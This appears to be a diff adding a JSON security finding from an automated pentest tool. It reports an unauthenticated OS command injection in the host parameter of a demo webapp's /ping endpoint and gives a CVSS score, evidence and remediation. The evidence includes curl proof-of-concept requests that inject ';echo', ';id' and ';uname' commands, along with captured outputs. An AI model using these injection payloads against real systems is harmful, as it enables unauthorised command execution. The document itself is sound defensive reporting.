@@ -1,0 +1,85 @@
+{
+	"id": "fnd_1daed55f",
+	"title": "OS command injection via host parameter on /ping",
+	"severity": "critical",
+	"cvss": 9.8,
+	"cwe": "CWE-78",
+	"owasp": "A03:2021",
+	"vuln_class": "command_injection",
+	"asset_ids": [
+		"ast_21a41152",
+		"ast_6925081f"
+	],
+	"endpoint": "http://127.0.0.1:18080/ping",
+	"parameter": "host",
+	"status": "verified",
+	"confidence": "observed",
+	"proof_basis": "executed_live",
+	"preconditions": "None - endpoint is unauthenticated and reachable from the network.",
+	"evidence": [
+		{
+			"id": "ev_17baac98",
+			"kind": "http_response",
+			"title": "Command injection PoC: injected '; echo exocomp-probe' is executed",
+			"source": "curl (webscanner manual probe)",
+			"command": "curl -sS -i -m 15 \"http://127.0.0.1:18080/ping?host=127.0.0.1%3Becho%20exocomp-probe\"",
+			"content": "$ curl -sS -i -m 10 \"http://127.0.0.1:18080/ping?host=127.0.0.1\"\nHTTP/1.0 200 OK\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\nDate: Mon, 14 Dec 2026 18:54:49 GMT\nContent-Type: text/plain; charset=utf-8\nContent-Length: 10\n\n127.0.0.1\n\n$ curl -sS -i -m 15 \"http://127.0.0.1:18080/ping?host=127.0.0.1%3Becho%20exocomp-probe\"\nHTTP/1.0 200 OK\nServer: exocomp-demo-webapp/1.0 Python/3.12.13\nDate: Mon, 14 Dec 2026 18:56:35 GMT\nContent-Type: text/plain; charset=utf-8\nContent-Length: 24\n\n127.0.0.1\nexocomp-probe",
+			"artifact": "./.exocomp/evidence/fnd_1daed55f/ev_17baac98-evidence.txt",
+			"sha256": "b23c1c5c81da69673ec4eb6ef9237fb5e802d266f18eccd105901a01799b440d",
+			"size": 505,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 19:59:39"
+		},
+		{
+			"id": "ev_6c7bff14",
+			"kind": "poc",
+			"title": "Go reproduction test: TestOSCommandInjectionViaPingHost (fnd_1daed55f)",
+			"source": "reproducer (Nikola Proofix)",
+			"artifact": "./.exocomp/evidence/fnd_1daed55f/ev_6c7bff14-command_injection_test.go",
+			"sha256": "4de029872fa0f7cfc776b79ed4440308f2a53b4bc9dca11dfb0f8a5287b4e7c0",
+			"size": 4220,
+			"content_type": "text/x-go",
+			"created_at": "2026-12-14 20:11:08"
+		},
+		{
+			"id": "ev_b076341c",
+			"kind": "http_response",
+			"title": "Captured responses: baseline /ping, ;echo exocomp-probe, ;id, ;uname -s",
+			"source": "Go test harness (exocomp-repro/findings/fnd_1daed55f)",
+			"artifact": "./.exocomp/evidence/fnd_1daed55f/ev_b076341c-fnd_1daed55f_ping_command_injection.txt",
+			"sha256": "6d311f4822a07fe94ce0cfb9da7648e9e96bb0c3859cfdade3d28514102e0264",
+			"size": 1643,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:08"
+		},
+		{
+			"id": "ev_78dd816b",
+			"kind": "test_run",
+			"title": "Test run: fnd_1daed55f command-injection reproduction (exit 0)",
+			"source": "reproducer (Nikola Proofix)",
+			"command": "go -C ./work/repro-1 test -v -count=1 ./findings/fnd_1daed55f/...",
+			"exit_code": 0,
+			"environment": {
+				"GO_BIN": "go1.27.4 linux/amd64",
+				"REPRO_EVIDENCE_DIR": "./work/repro-1/evidence",
+				"REPRO_TARGET_URL": "http://127.0.0.1:18080",
+				"container": "none (containers.Images returned 0 images; tests executed directly in the sandbox host against 127.0.0.1:18080)"
+			},
+			"content": "$ go -C ./work/repro-1 test -count=1 ./findings/fnd_1daed55f/...\nok  \texocomp-repro/findings/fnd_1daed55f\t0.012s\nexit code: 0\n\nVerbose run assertion lines (same command with -v):\n  VERIFIED: injected `id` executed as: uid=65534(nobody) gid=65534(nogroup)\n  fnd_1daed55f REPRODUCED: unauthenticated OS command execution on /ping?host=\n\nObserved (3 independent probes, all HTTP 200):\n  GET /ping?host=127.0.0.1                          -\u003e body \"127.0.0.1\\n\" (10 bytes, baseline, no marker)\n  GET /ping?host=127.0.0.1%3Becho%20exocomp-probe   -\u003e body \"127.0.0.1\\nexocomp-probe\\n\" (24 bytes)\n  GET /ping?host=127.0.0.1%3Bid                     -\u003e body \"127.0.0.1\\nuid=65534(nobody) gid=65534(nogroup) groups=65534(nogroup)\\n\" (69 bytes)\n  GET /ping?host=127.0.0.1%3Buname%20-s             -\u003e body \"127.0.0.1\\nLinux\\n\" (16 bytes)\n\nThe uid/gid and \"Linux\" values cannot be a reflection of the request text, so they\nprove command execution by the service account (nobody, uid 65534).",
+			"artifact": "./.exocomp/evidence/fnd_1daed55f/ev_78dd816b-evidence.txt",
+			"sha256": "e0ac801f89c5291e0bc7c5d5f4b0299f157f1cc9a1bdbf5e64ae3d078591f428",
+			"size": 976,
+			"content_type": "text/plain",
+			"created_at": "2026-12-14 20:11:08"
+		}
+	],
+	"reproduction": "1) GET http://127.0.0.1:18080/ping?host=127.0.0.1 -\u003e body \"127.0.0.1\".\n2) GET http://127.0.0.1:18080/ping?host=127.0.0.1%3Becho%20exocomp-probe -\u003e body \"127.0.0.1\\nexocomp-probe\" (HTTP 200, 24 bytes). The injected shell metacharacter is executed by the server.",
+	"impact": "Unauthenticated remote code execution as the webapp service user: full read/write of the filesystem reachable by the service, ability to run arbitrary commands, exfiltrate application data, and pivot inside the container/network.",
+	"remediation": "Never pass user input to a shell. Use subprocess with an argument list (no shell=True) and strict allow-list validation of the host value (e.g. IPv4/IPv6 literal or resolvable hostname regex), and drop the ping diagnostic endpoint from production.",
+	"counterevidence": "",
+	"source_scan_id": "recon-web-manual-curl",
+	"created_at": "2026-12-14 19:59:13",
+	"updated_at": "2026-12-14 20:11:09",
+	"verified_at": "2026-12-14 20:11:09",
+	"verified_by": "Nikola Proofix"
+}
